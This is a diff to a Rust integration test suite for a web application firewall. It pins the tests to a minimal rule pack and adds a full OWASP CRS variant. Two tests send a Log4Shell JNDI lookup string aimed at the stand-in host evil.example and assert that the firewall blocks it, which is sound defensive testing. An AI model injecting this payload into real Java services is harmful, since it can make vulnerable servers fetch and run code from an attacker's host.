@@ -21,6 +21,14 @@
 // DATABASE_URL=postgresql://prx_waf:prx_waf@127.0.0.1:15432/prx_waf \
 //   cargo test -p waf-engine --test content_security_engine_parity -- --ignored --nocapture
 // ```
+//
+// Rule pack (A10): every engine here loads the **minimal** pack, selected
+// explicitly, because these tests pin the native detectors and the
+// custom-rule / sensitive / CrowdSec fall-through, not the CRS. Before A10
+// the pack came from the working directory — the minimal pack from the crate
+// directory, the full CRS from the repository root — and the CRS
+// fall-through assertion changed result with it. The one CRS expectation is
+// now stated per pack: `minimal_pack_*` and `full_crs_*`.
 
 #![allow(clippy::unwrap_used, clippy::expect_used)]
 
@@ -30,7 +38,7 @@ use std::time::Instant;
 
 use bytes::Bytes;
 use waf_common::content_security_config::{ContentSecurityConfig, SemanticBudgetConfig};
-use waf_common::{HostConfig, Phase, RequestCtx, WafAction};
+use waf_common::{HostConfig, OwaspConfig, Phase, RequestCtx, RulePack, WafAction};
 use waf_engine::checks::content_security::Lane2Clock;
 use waf_engine::crowdsec::{
     AppSecClient, AppSecConfig, CrowdSecChecker, CrowdSecConfig, Decision, DecisionCache, DecisionStream,
@@ -53,6 +61,28 @@ fn lane2_on_a_frozen_clock(cfg: &ContentSecurityConfig) -> RuntimeContentSecurit
     content_security.lane2_clock = Lane2Clock::from_fn(move || frozen);
     content_security.lane1_clock = Lane2Clock::from_fn(move || frozen);
     content_security
+}
+
+/// The minimal rule pack, selected explicitly (A10).
+fn minimal_pack_config() -> WafEngineConfig {
+    WafEngineConfig {
+        owasp: OwaspConfig {
+            rule_pack: RulePack::Minimal,
+            ..OwaspConfig::default()
+        },
+        ..WafEngineConfig::default()
+    }
+}
+
+/// The shipped `rules/owasp-crs` pack, by absolute path (A10).
+fn full_crs_config() -> WafEngineConfig {
+    WafEngineConfig {
+        owasp: OwaspConfig {
+            rules_dir: Some(std::path::Path::new(env!("CARGO_MANIFEST_DIR")).join("../../rules/owasp-crs")),
+            ..OwaspConfig::default()
+        },
+        ..WafEngineConfig::default()
+    }
 }
 
 fn database_url() -> String {
@@ -93,7 +123,7 @@ fn make_ctx(query: &str, body: &str, log_only: bool) -> RequestCtx {
 async fn engine() -> WafEngine {
     let db = Arc::new(Database::connect(&database_url(), 5).await.expect("connect Postgres"));
     db.migrate().await.expect("migrate");
-    WafEngine::new(db, WafEngineConfig::default())
+    WafEngine::new(db, minimal_pack_config())
 }
 
 // ── Real short-circuit order through inspect ─────────────────────────────────
@@ -242,7 +272,7 @@ fn ensure_crypto_provider() {
 async fn engine_with_db() -> (WafEngine, Arc<Database>) {
     let db = Arc::new(Database::connect(&database_url(), 5).await.expect("connect Postgres"));
     db.migrate().await.expect("migrate");
-    let eng = WafEngine::new(Arc::clone(&db), WafEngineConfig::default());
+    let eng = WafEngine::new(Arc::clone(&db), minimal_pack_config());
     (eng, db)
 }
 
@@ -693,14 +723,41 @@ async fn fallthrough_custom_block_uses_custom_status() {
 
 #[tokio::test]
 #[ignore = "requires live Postgres; run with --ignored"]
-async fn fallthrough_crs_only_blocks_by_owasp() {
+async fn minimal_pack_fallthrough_crs_only_blocks_by_owasp() {
     let (eng, _db) = engine_with_db().await;
+    assert_eq!(eng.owasp_check().rule_count(), 3, "the minimal pack is loaded");
     // Log4shell payload: not a legacy four-checker hit, caught only by OWASP CRS.
     let mut ctx = base_ctx("198.51.100.44", "h1");
     set_body(&mut ctx, "${jndi:ldap://evil.example/a}");
     let d = eng.inspect_body(&mut ctx).await;
     assert!(matches!(d.action, WafAction::Block { .. }));
     assert_eq!(d.result.expect("owasp").phase, Phase::Owasp);
+}
+
+/// The same fall-through on the full CRS: CRS-944150 reads the request
+/// arguments, so the payload is sent as a form field. (The minimal pack's
+/// `Log4Shell` rule reads every surface, the raw untyped body included; the CRS
+/// rule, like upstream's, reads arguments, headers and cookies, so an untyped
+/// GET body is not its input.)
+#[tokio::test]
+#[ignore = "requires live Postgres; run with --ignored"]
+async fn full_crs_fallthrough_crs_only_blocks_by_owasp() {
+    let db = Arc::new(Database::connect(&database_url(), 5).await.expect("connect Postgres"));
+    db.migrate().await.expect("migrate");
+    let eng = WafEngine::new(db, full_crs_config());
+    assert!(eng.owasp_check().rule_count() > 100, "the full CRS is loaded");
+    let mut ctx = base_ctx("198.51.100.47", "h1");
+    ctx.method = "POST".to_string();
+    ctx.headers.insert(
+        "content-type".to_string(),
+        "application/x-www-form-urlencoded".to_string(),
+    );
+    set_body(&mut ctx, "q=${jndi:ldap://evil.example/a}");
+    let d = eng.inspect_body(&mut ctx).await;
+    assert!(matches!(d.action, WafAction::Block { .. }), "{:?}", d.action);
+    let result = d.result.expect("owasp");
+    assert_eq!(result.phase, Phase::Owasp);
+    assert_eq!(result.rule_id.as_deref(), Some("CRS-944150"));
 }
 
 #[tokio::test]
@@ -858,7 +915,7 @@ async fn engine_with_semantic_enforce() -> WafEngine {
         db,
         WafEngineConfig {
             content_security,
-            ..WafEngineConfig::default()
+            ..minimal_pack_config()
         },
     )
 }
@@ -937,7 +994,7 @@ async fn engine_with_semantic_enforce_tiny_budget() -> WafEngine {
         db,
         WafEngineConfig {
             content_security,
-            ..WafEngineConfig::default()
+            ..minimal_pack_config()
         },
     )
 }
@@ -1016,7 +1073,7 @@ async fn engine_with_shadow_sqli() -> (WafEngine, Arc<Database>) {
         Arc::clone(&db),
         WafEngineConfig {
             content_security,
-            ..WafEngineConfig::default()
+            ..minimal_pack_config()
         },
     );
     (eng, db)
@@ -1129,7 +1186,7 @@ async fn engine_with_enforce_sqli() -> (WafEngine, Arc<Database>) {
         Arc::clone(&db),
         WafEngineConfig {
             content_security,
-            ..WafEngineConfig::default()
+            ..minimal_pack_config()
         },
     );
     (eng, db)
@@ -1301,7 +1358,7 @@ async fn engine_with_shadow_rce_traversal() -> (WafEngine, Arc<Database>) {
         Arc::clone(&db),
         WafEngineConfig {
             content_security,
-            ..WafEngineConfig::default()
+            ..minimal_pack_config()
         },
     );
     (eng, db)
@@ -1495,7 +1552,7 @@ async fn engine_with_shadow_all_families() -> WafEngine {
         db,
         WafEngineConfig {
             content_security,
-            ..WafEngineConfig::default()
+            ..minimal_pack_config()
         },
     )
 }
